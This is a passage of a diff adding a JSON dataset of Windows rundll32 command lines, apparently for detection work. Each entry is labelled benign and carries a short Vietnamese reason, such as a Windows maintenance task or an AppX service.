+   "reason": "COM server của Windows, cha là svchost DcomLaunch",
+   "command": "C:\\WINDOWS\\System32\\rundll32.exe C:\\WINDOWS\\System32\\shell32.dll,SHCreateLocalServerRunDll {9aa46009-3ce0-458a-a354-715610a075e6} -Embedding"
+  },
+  {
+   "guid": "{8223a6b9-21e0-6902-3d04-000000002b00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "C:\\WINDOWS\\system32\\rundll32.exe C:\\WINDOWS\\system32\\AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{8223a6b9-246b-6902-ca04-000000002b00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "dịch vụ AppX",
+   "command": "C:\\WINDOWS\\system32\\rundll32.exe C:\\WINDOWS\\system32\\AppXDeploymentExtensions.OneCore.dll,ShellRefresh"
+  },
+  {
+   "guid": "{8223a6b9-249a-6902-d004-000000002b00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "tác vụ bảo trì của Windows",
+   "command": "\"C:\\WINDOWS\\system32\\rundll32.exe\" Windows.Storage.ApplicationData.dll,CleanupTemporaryState"
+  },
+  {
+   "guid": "{8223a6b9-249b-6902-d904-000000002b00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "tác vụ bảo trì của Windows",
+   "command": "\"C:\\WINDOWS\\system32\\rundll32.exe\" C:\\WINDOWS\\system32\\Windows.StateRepositoryClient.dll,StateRepositoryDoMaintenanceTasks"
+  },
+  {
+   "guid": "{8223a6b9-249b-6902-dc04-000000002b00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "tác vụ bảo trì của Windows",
+   "command": "\"C:\\WINDOWS\\system32\\rundll32.exe\" C:\\WINDOWS\\system32\\CapabilityAccessManager.dll,CapabilityAccessManagerDoStoreMaintenance"
+  },
+  {
+   "guid": "{8223a6b9-249b-6902-dd04-000000002b00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "tác vụ bảo trì của Windows",
+   "command": "\"C:\\WINDOWS\\system32\\rundll32.exe\" Startupscan.dll,SusRunTask"
+  },
+  {
+   "guid": "{8223a6b9-249b-6902-de04-000000002b00}",
+   "binary": "rundll32",
+   "label": "benign",
+   "reason": "tác vụ bảo trì của Windows",
+   "command": "\"C:\\WINDOWS\\system32\\rundll32.exe\" dfdts.dll,DfdGetDefaultPolicyAndSMART"
+  }
+ ]
+}
